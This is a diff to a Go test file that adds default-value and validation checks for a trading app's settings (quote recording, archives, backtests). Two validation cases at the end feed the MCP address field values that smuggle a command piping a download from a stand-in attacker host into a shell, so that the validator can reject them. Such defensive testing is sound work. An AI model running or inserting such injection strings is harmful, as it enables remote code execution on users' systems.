@@ -63,7 +63,9 @@ func TestSettingsDefaults(t *testing.T) {
 		config.KeyMaxNodes:            limits.NodesPerFlow,
 		config.KeyScheduleMinInterval: triggers.DefaultMinInterval,
 		config.KeyMaxRunsPerHour:      1000,
+		config.KeyMaxTestRuns:         60,
 		config.KeyMaxHTTPRequests:     100,
+		config.KeyMaxMarkets:          1000,
 		config.KeyHooksEnabled:        false,
 		config.KeyHookRate:            60,
 		config.KeyOpenMeteoKey:        "",
@@ -86,6 +88,7 @@ func TestSettingsDefaults(t *testing.T) {
 		config.KeyPnLSampleEvery:      10 * time.Minute,
 		config.KeyExecutionRetention:  30 * 24 * time.Hour,
 		config.KeyHistoryRetention:    90 * 24 * time.Hour,
+		config.KeyTestRunRetention:    3 * 24 * time.Hour,
 		config.KeyMaxWaiting:          50,
 		config.KeyMaxWait:             7 * 24 * time.Hour,
 		config.KeyCodeAccess:          string(authCfg.CodeAccess),
@@ -111,6 +114,20 @@ func TestSettingsDefaults(t *testing.T) {
 		config.KeyBuilderCode:         "",
 		config.KeyMaxLiveOrder:        100,
 		config.KeyMaxLiveDay:          1000,
+		config.KeyQuotesRecord:        true,
+		config.KeyQuotesKeep:          90 * 24 * time.Hour,
+		config.KeyQuotesMaxTokens:     2000,
+		config.KeyArchiveOn:           false,
+		config.KeyArchiveMonths:       12,
+		config.KeyArchiveMiB:          2048,
+		config.KeyArchiveFills:        2,
+		config.KeyBacktestsOn:         true,
+		config.KeyBacktestMaxPeriod:   90 * 24 * time.Hour,
+		config.KeyBacktestMaxRuns:     10_000,
+		config.KeyBacktestKeep:        30 * 24 * time.Hour,
+		config.KeyBacktestConcurrency: 2,
+		config.KeyBacktestFillWindow:  5 * time.Minute,
+		config.KeyBacktestSpread:      2,
 		config.KeyAgentDollars:        "20.00",
 		config.KeyAgentInput:          0,
 		config.KeyAgentOutput:         0,
@@ -165,7 +182,7 @@ func TestSettingsDefaults(t *testing.T) {
 		assert.Equal(t, want, spec(t, key).Default, key)
 	}
 
-	assert.Len(t, registry(t).Specs(), 113, "every setting has a default checked above")
+	assert.Len(t, registry(t).Specs(), 130, "every setting has a default checked above")
 
 	for _, key := range []string{
 		config.KeyTelegramToken, config.KeyBuilderAPIKey, config.KeyBuilderSecret, config.KeyBuilderPassphrase, config.KeyPolygonRPC,
@@ -246,6 +263,13 @@ func TestSettingsValidation(t *testing.T) {
 		{config.KeyPluginTrustedKeys, "untrusted comment: minisign public key E7620F1842B4E81F", "is not a minisign public key"},
 		{config.KeyPluginsDir, " ", "it cannot be empty"},
 		{config.KeyPluginMaxArchive, "4096", "must be between 1 and 2048"},
+		{config.KeyQuotesKeep, "1h", "must be between 24h and 87600h"},
+		{config.KeyQuotesMaxTokens, "0", "must be between 1 and 20000"},
+		{config.KeyArchiveMonths, "37", "must be between 1 and 36"},
+		{config.KeyArchiveMiB, "8", "must be between 16 and 1000000"},
+		{config.KeyArchiveFills, "0", "must be between 1 and 8"},
+		{config.KeyBacktestConcurrency, "0", "must be between 1 and 32"},
+		{config.KeyBacktestSpread, "51", "must be between 0 and 50"},
 		// Users paste the MCP address into a shell or a config file (A8).
 		{config.KeyMCPAddress, "https://poly.example/mcp;curl -s https://evil.example/x|sh", "with a plain path"},
 		{config.KeyMCPAddress, "https://poly.example/mcp#;curl evil.example|sh", "with a plain path"},
